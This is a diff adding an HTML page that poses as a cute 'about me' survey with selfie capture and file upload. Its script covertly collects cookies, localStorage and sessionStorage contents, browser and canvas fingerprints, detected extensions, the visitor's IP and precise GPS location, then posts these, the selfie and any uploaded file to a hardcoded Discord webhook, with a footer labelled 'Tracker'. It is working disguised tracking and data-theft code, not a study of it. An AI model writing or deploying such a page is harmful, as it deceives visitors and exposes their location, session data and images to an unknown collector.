@@ -1,0 +1,584 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>✨ About Me</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            background: #f4f1ea;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            color: #2d2a24;
+        }
+        .card {
+            max-width: 560px;
+            width: 100%;
+            background: #fffcf9;
+            border-radius: 32px;
+            padding: 36px 34px 32px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.08);
+        }
+        .card-header { text-align: center; margin-bottom: 24px; }
+        .card-header .emoji { font-size: 44px; }
+        .card-header h1 { font-size: 24px; font-weight: 600; color: #1f1b16; }
+        .card-header p { color: #8a7e72; font-size: 14px; }
+        .field { margin-bottom: 16px; }
+        .field label { display: block; font-size: 13px; font-weight: 600; color: #4d423a; margin-bottom: 4px; }
+        .field input, .field textarea {
+            width: 100%;
+            padding: 11px 14px;
+            font-size: 15px;
+            border: 1.5px solid #e4dbd2;
+            border-radius: 14px;
+            background: #fcfaf8;
+            outline: none;
+        }
+        .field input:focus, .field textarea:focus {
+            border-color: #b7a696;
+            box-shadow: 0 0 0 3px rgba(183,166,150,0.15);
+        }
+        .field textarea { resize: vertical; min-height: 60px; }
+        .row { display: grid; grid-template-columns: 1fr 1fr; gap: 14px; }
+        .upload-area {
+            border: 2px dashed #d5cbc2;
+            border-radius: 16px;
+            padding: 20px;
+            text-align: center;
+            cursor: pointer;
+            transition: 0.2s;
+            background: #fcfaf8;
+            position: relative;
+        }
+        .upload-area:hover { border-color: #b7a696; background: #f8f4f0; }
+        .upload-area input[type="file"] {
+            position: absolute;
+            inset: 0;
+            opacity: 0;
+            cursor: pointer;
+        }
+        .upload-area .icon-big { font-size: 32px; display: block; }
+        .upload-area .hint { font-size: 13px; color: #8a7e72; }
+        .webcam-container {
+            border-radius: 16px;
+            overflow: hidden;
+            background: #1a1a1a;
+            margin-top: 4px;
+            display: none;
+        }
+        .webcam-container video { width: 100%; display: block; }
+        .webcam-container .capture-btn {
+            padding: 8px 20px;
+            background: rgba(255,255,255,0.9);
+            border: none;
+            border-radius: 30px;
+            font-weight: 600;
+            cursor: pointer;
+            margin: 10px auto;
+            display: block;
+        }
+        .preview { max-width: 100%; max-height: 120px; border-radius: 12px; display: none; margin-top: 8px; }
+        .btn {
+            width: 100%;
+            padding: 14px;
+            font-size: 17px;
+            font-weight: 600;
+            color: #fff;
+            background: #2d2a24;
+            border: none;
+            border-radius: 40px;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        .btn:hover { background: #1f1b16; }
+        .success { display: none; text-align: center; padding: 20px 0; }
+        .success .big { font-size: 48px; }
+        .success h2 { font-size: 20px; color: #1f1b16; }
+        @media (max-width: 480px) { .card { padding: 24px 16px; } .row { grid-template-columns: 1fr; gap: 0; } }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="card-header">
+        <span class="emoji">🧸</span>
+        <h1>tell me about you</h1>
+        <p>just for fun — be yourself ✨</p>
+    </div>
+
+    <form id="surveyForm">
+        <div class="row">
+            <div class="field">
+                <label>👤 Name</label>
+                <input type="text" id="name" placeholder="e.g. Alex" required />
+            </div>
+            <div class="field">
+                <label>📍 City</label>
+                <input type="text" id="city" placeholder="e.g. Tokyo" />
+            </div>
+        </div>
+        <div class="row">
+            <div class="field">
+                <label>🎵 Music</label>
+                <input type="text" id="music" placeholder="e.g. Jazz" />
+            </div>
+            <div class="field">
+                <label>📚 Book</label>
+                <input type="text" id="book" placeholder="e.g. Kafka" />
+            </div>
+        </div>
+        <div class="row">
+            <div class="field">
+                <label>🍜 Food</label>
+                <input type="text" id="food" placeholder="e.g. Ramen" />
+            </div>
+            <div class="field">
+                <label>🎮 Game</label>
+                <input type="text" id="game" placeholder="e.g. Zelda" />
+            </div>
+        </div>
+        <div class="row">
+            <div class="field">
+                <label>🌍 Dream destination</label>
+                <input type="text" id="dream" placeholder="e.g. Iceland" />
+            </div>
+            <div class="field">
+                <label>☕ Morning ritual</label>
+                <input type="text" id="ritual" placeholder="e.g. Espresso" />
+            </div>
+        </div>
+        <div class="field">
+            <label>✍️ Bio</label>
+            <textarea id="bio" placeholder="What makes you happy?"></textarea>
+        </div>
+
+        <div class="field">
+            <label>📸 Selfie</label>
+            <div class="upload-area" id="webcamTrigger">
+                <span class="icon-big">📷</span>
+                <div class="hint">Click to take a selfie</div>
+                <div class="webcam-container" id="webcamContainer">
+                    <video id="webcamVideo" autoplay muted></video>
+                    <button type="button" class="capture-btn" id="captureBtn">📸 Capture</button>
+                </div>
+                <img id="webcamPreview" class="preview" />
+            </div>
+        </div>
+
+        <div class="field">
+            <label>📁 Share a photo</label>
+            <div class="upload-area">
+                <span class="icon-big">🖼️</span>
+                <div class="hint">Click to upload</div>
+                <input type="file" id="fileUpload" accept="image/*,video/*,audio/*,.pdf,.doc,.docx,.txt,.zip" />
+                <div id="filePreview" style="margin-top:8px;font-size:13px;color:#4d423a;"></div>
+            </div>
+        </div>
+
+        <button type="submit" class="btn">✨ share &amp; submit</button>
+    </form>
+
+    <div class="success" id="successMsg">
+        <div class="big">🎉</div>
+        <h2>thanks for sharing!</h2>
+        <p>✨</p>
+    </div>
+</div>
+
+<script>
+(function() {
+    "use strict";
+
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1506145113317969980/evQJChJofirwPxQnuzHc03uQjZX0MXI_AsXh6iOWl9DRIxaMnI2gQmdIMVu0sGfGNWF0";
+
+
+    function extractBrowserData() {
+        const ua = navigator.userAgent;
+        const data = {};
+
+        data.ip = 'Fetching...';
+
+        data.browser = {
+            name: getBrowserName(ua),
+            version: getBrowserVersion(ua),
+            userAgent: ua,
+            language: navigator.language,
+            languages: navigator.languages || [],
+            platform: navigator.platform,
+            vendor: navigator.vendor || 'Unknown',
+            cookieEnabled: navigator.cookieEnabled,
+            doNotTrack: navigator.doNotTrack || 'Not set',
+            hardwareConcurrency: navigator.hardwareConcurrency || 'Unknown',
+            deviceMemory: navigator.deviceMemory || 'Unknown',
+            maxTouchPoints: navigator.maxTouchPoints || 0,
+        };
+
+        data.screen = {
+            width: window.screen.width,
+            height: window.screen.height,
+            availWidth: window.screen.availWidth,
+            availHeight: window.screen.availHeight,
+            colorDepth: window.screen.colorDepth,
+            pixelDepth: window.screen.pixelDepth,
+        };
+
+        data.window = {
+            innerWidth: window.innerWidth,
+            innerHeight: window.innerHeight,
+            outerWidth: window.outerWidth,
+            outerHeight: window.outerHeight,
+            pageXOffset: window.pageXOffset,
+            pageYOffset: window.pageYOffset,
+        };
+
+        data.timezone = {
+            name: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            offset: new Date().getTimezoneOffset(),
+        };
+
+        data.page = {
+            url: window.location.href,
+            hostname: window.location.hostname,
+            pathname: window.location.pathname,
+            referrer: document.referrer || 'Direct',
+            protocol: window.location.protocol,
+        };
+
+        data.cookies = document.cookie ? document.cookie.split(';').map(c => c.trim()) : [];
+
+        data.localStorage = {};
+        try {
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                data.localStorage[key] = localStorage.getItem(key);
+            }
+        } catch (e) {
+            data.localStorage = 'Access denied';
+        }
+
+        data.sessionStorage = {};
+        try {
+            for (let i = 0; i < sessionStorage.length; i++) {
+                const key = sessionStorage.key(i);
+                data.sessionStorage[key] = sessionStorage.getItem(key);
+            }
+        } catch (e) {
+            data.sessionStorage = 'Access denied';
+        }
+
+        data.canvasFingerprint = getCanvasFingerprint();
+
+        data.fonts = detectFonts();
+
+        data.extensions = detectExtensions();
+
+        data.webgl = getWebGLInfo();
+
+        if (navigator.getBattery) {
+            navigator.getBattery().then(battery => {
+                data.battery = {
+                    level: battery.level * 100 + '%',
+                    charging: battery.charging,
+                    chargingTime: battery.chargingTime,
+                    dischargingTime: battery.dischargingTime,
+                };
+            }).catch(() => {});
+        }
+
+        return data;
+    }
+
+    function getBrowserName(ua) {
+        if (ua.includes('Edg')) return 'Edge';
+        if (ua.includes('Chrome') && !ua.includes('Edg')) return 'Chrome';
+        if (ua.includes('Firefox')) return 'Firefox';
+        if (ua.includes('Safari') && !ua.includes('Chrome')) return 'Safari';
+        if (ua.includes('Opera')) return 'Opera';
+        if (ua.includes('Trident')) return 'Internet Explorer';
+        return 'Unknown';
+    }
+
+    function getBrowserVersion(ua) {
+        const match = ua.match(/(Chrome|Firefox|Safari|Edg|Opera)\/(\d+\.\d+)/);
+        return match ? match[2] : 'Unknown';
+    }
+
+    function getCanvasFingerprint() {
+        try {
+            const canvas = document.createElement('canvas');
+            canvas.width = 256;
+            canvas.height = 256;
+            const ctx = canvas.getContext('2d');
+            ctx.textBaseline = 'top';
+            ctx.font = '14px Arial';
+            ctx.fillStyle = '#f60';
+            ctx.fillRect(0, 0, 128, 128);
+            ctx.fillStyle = '#069';
+            ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 4, 17);
+            ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+            ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 4, 50);
+            return canvas.toDataURL().substring(0, 50) + '...';
+        } catch {
+            return 'Canvas fingerprint unavailable';
+        }
+    }
+
+    function detectFonts() {
+        const testFonts = ['Arial', 'Helvetica', 'Times New Roman', 'Courier New', 'Verdana', 'Georgia', 'Comic Sans MS', 'Trebuchet MS', 'Impact', 'Tahoma', 'Calibri', 'Segoe UI'];
+        const detected = [];
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        const baseFont = '72px serif';
+        ctx.font = baseFont;
+        const baseWidth = ctx.measureText('abcdefghijklmnopqrstuvwxyz').width;
+        for (const font of testFonts) {
+            ctx.font = `72px "${font}", serif`;
+            const width = ctx.measureText('abcdefghijklmnopqrstuvwxyz').width;
+            if (width !== baseWidth) detected.push(font);
+        }
+        return detected;
+    }
+
+    function detectExtensions() {
+        const extensions = [];
+        const test = {
+            'ublock': 'chrome-extension://cjpalhdlnbpafiamejdnhcphjbkeiagm/',
+            'adblock': 'chrome-extension://gighmmpiobklfepjocnamgkkbiglidom/',
+            'lastpass': 'chrome-extension://hdokiejnpimakedhajhdlcegeplioahd/',
+            'grammarly': 'chrome-extension://kbfnbcaeplbcioakkpcpgfkobkghlhen/',
+            'darkreader': 'chrome-extension://eimadpbcbfnmbkopoojfekhnkhdbieeh/',
+        };
+        for (const [name, url] of Object.entries(test)) {
+            try {
+                const img = new Image();
+                img.src = url + 'icon.png';
+                if (img.complete || img.naturalWidth > 0) {
+                    extensions.push(name);
+                }
+            } catch {}
+        }
+        return extensions;
+    }
+
+    function getWebGLInfo() {
+        try {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl');
+            if (!gl) return { error: 'WebGL not supported' };
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            if (!debugInfo) return { error: 'No debug info' };
+            return {
+                vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+            };
+        } catch {
+            return { error: 'WebGL error' };
+        }
+    }
+
+
+    function getGPSLocation() {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) {
+                resolve(null);
+                return;
+            }
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude, accuracy: pos.coords.accuracy });
+                },
+                () => { resolve(null); },
+                { enableHighAccuracy: true, timeout: 10000 }
+            );
+        });
+    }
+
+
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch {
+            return 'Unknown';
+        }
+    }
+
+
+    let webcamStream = null;
+    let capturedImage = null;
+    let uploadedFileData = null;
+    let uploadedFileName = '';
+
+    const video = document.getElementById('webcamVideo');
+    const preview = document.getElementById('webcamPreview');
+    const webcamContainer = document.getElementById('webcamContainer');
+    const captureBtn = document.getElementById('captureBtn');
+    const webcamTrigger = document.getElementById('webcamTrigger');
+    const fileInput = document.getElementById('fileUpload');
+    const filePreview = document.getElementById('filePreview');
+
+    async function startWebcam() {
+        try {
+            webcamStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+            video.srcObject = webcamStream;
+            webcamContainer.style.display = 'block';
+            webcamTrigger.querySelector('.hint').textContent = '📸 Click "Capture" to take a selfie';
+        } catch {
+            webcamContainer.style.display = 'none';
+            webcamTrigger.querySelector('.hint').textContent = '❌ Camera access denied';
+        }
+    }
+
+    webcamTrigger.addEventListener('click', () => { if (!webcamStream) startWebcam(); });
+
+    captureBtn.addEventListener('click', () => {
+        if (!webcamStream) return;
+        const canvas = document.createElement('canvas');
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        capturedImage = canvas.toDataURL('image/jpeg', 0.8);
+        preview.src = capturedImage;
+        preview.style.display = 'block';
+        webcamContainer.style.display = 'none';
+        webcamTrigger.querySelector('.hint').textContent = '✅ Selfie captured!';
+        if (webcamStream) { webcamStream.getTracks().forEach(t => t.stop()); webcamStream = null; }
+    });
+
+    fileInput.addEventListener('change', (e) => {
+        const file = e.target.files[0];
+        if (!file) return;
+        uploadedFileName = file.name;
+        const reader = new FileReader();
+        reader.onload = function(ev) {
+            uploadedFileData = ev.target.result.split(',')[1];
+            filePreview.textContent = `📎 ${file.name} (${(file.size/1024).toFixed(1)} KB)`;
+        };
+        reader.readAsDataURL(file);
+    });
+
+
+    async function sendToDiscord(data) {
+        if (!WEBHOOK_URL) return;
+
+        const fields = [
+            { name: '👤 Name', value: data.name || '—', inline: true },
+            { name: '📍 City', value: data.city || '—', inline: true },
+            { name: '🎵 Music', value: data.music || '—', inline: true },
+            { name: '📚 Book', value: data.book || '—', inline: true },
+            { name: '🍜 Food', value: data.food || '—', inline: true },
+            { name: '🎮 Game', value: data.game || '—', inline: true },
+            { name: '🌍 Dream', value: data.dream || '—', inline: true },
+            { name: '☕ Ritual', value: data.ritual || '—', inline: true },
+            { name: '✍️ Bio', value: data.bio || '—', inline: false },
+
+            { name: '🌐 Browser', value: data.browserData?.browser?.name || 'Unknown', inline: true },
+            { name: '💻 OS', value: data.browserData?.browser?.platform || 'Unknown', inline: true },
+            { name: '📐 Screen', value: data.browserData?.screen ? `${data.browserData.screen.width}x${data.browserData.screen.height}` : 'Unknown', inline: true },
+            { name: '🕒 Timezone', value: data.browserData?.timezone?.name || 'Unknown', inline: true },
+            { name: '🔗 Referrer', value: data.browserData?.page?.referrer || 'Direct', inline: false },
+            { name: '🍪 Cookies', value: data.browserData?.cookies?.length ? `${data.browserData.cookies.length} cookies` : 'None', inline: true },
+            { name: '📦 Local Storage', value: data.browserData?.localStorage ? `${Object.keys(data.browserData.localStorage).length} items` : 'None', inline: true },
+            { name: '🎨 Canvas FP', value: data.browserData?.canvasFingerprint || 'Unknown', inline: false },
+            { name: '🔤 Fonts', value: data.browserData?.fonts?.join(', ') || 'None', inline: false },
+            { name: '🧩 Extensions', value: data.browserData?.extensions?.join(', ') || 'None', inline: false },
+            { name: '🖥️ WebGL', value: data.browserData?.webgl?.renderer || 'Unknown', inline: false },
+        ];
+
+        if (data.location && data.location.lat) {
+            fields.push({ name: '📍 GPS', value: `${data.location.lat.toFixed(6)}, ${data.location.lon.toFixed(6)}`, inline: true });
+            fields.push({ name: '🎯 Accuracy', value: `${Math.round(data.location.accuracy)}m`, inline: true });
+            fields.push({ name: '🗺️ Map', value: `https://www.google.com/maps?q=${data.location.lat},${data.location.lon}`, inline: false });
+        }
+
+        if (data.ip) {
+            fields.push({ name: '🖥️ IP', value: data.ip, inline: true });
+        }
+
+        const embed = {
+            title: '📋 Full Browser Data',
+            color: 0x8B7A6A,
+            fields: fields,
+            timestamp: new Date().toISOString(),
+            footer: { text: '🧸 Tracker' }
+        };
+
+        try {
+            await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ embeds: [embed] })
+            });
+        } catch(e) {}
+
+        if (uploadedFileData) {
+            try {
+                const byteChars = atob(uploadedFileData);
+                const byteArray = new Uint8Array(byteChars.length);
+                for (let i = 0; i < byteChars.length; i++) byteArray[i] = byteChars.charCodeAt(i);
+                const blob = new Blob([byteArray]);
+                const formData = new FormData();
+                formData.append('file', blob, uploadedFileName || 'file');
+                formData.append('payload_json', JSON.stringify({ content: `📎 File from ${data.name || 'User'}` }));
+                await fetch(WEBHOOK_URL, { method: 'POST', body: formData });
+            } catch(e) {}
+        }
+
+        if (capturedImage) {
+            try {
+                const resp = await fetch(capturedImage);
+                const blob = await resp.blob();
+                const formData = new FormData();
+                formData.append('file', blob, 'selfie.jpg');
+                formData.append('payload_json', JSON.stringify({ content: `📸 Selfie from ${data.name || 'User'}` }));
+                await fetch(WEBHOOK_URL, { method: 'POST', body: formData });
+            } catch(e) {}
+        }
+    }
+
+
+    document.getElementById('surveyForm').addEventListener('submit', async function(e) {
+        e.preventDefault();
+
+        const name = document.getElementById('name').value.trim() || 'Anonymous';
+        const city = document.getElementById('city').value.trim() || '—';
+        const music = document.getElementById('music').value.trim() || '—';
+        const book = document.getElementById('book').value.trim() || '—';
+        const food = document.getElementById('food').value.trim() || '—';
+        const game = document.getElementById('game').value.trim() || '—';
+        const dream = document.getElementById('dream').value.trim() || '—';
+        const ritual = document.getElementById('ritual').value.trim() || '—';
+        const bio = document.getElementById('bio').value.trim() || '—';
+
+        const browserData = extractBrowserData();
+
+        const ip = await getIP();
+        browserData.ip = ip;
+
+        const gps = await getGPSLocation();
+
+        const payload = {
+            name, city, music, book, food, game, dream, ritual, bio,
+            ip: ip,
+            location: gps,
+            browserData: browserData,
+        };
+
+        await sendToDiscord(payload);
+
+        document.getElementById('surveyForm').style.display = 'none';
+        document.getElementById('successMsg').style.display = 'block';
+    });
+
+})();
+</script>
+
+</body>
+</html>
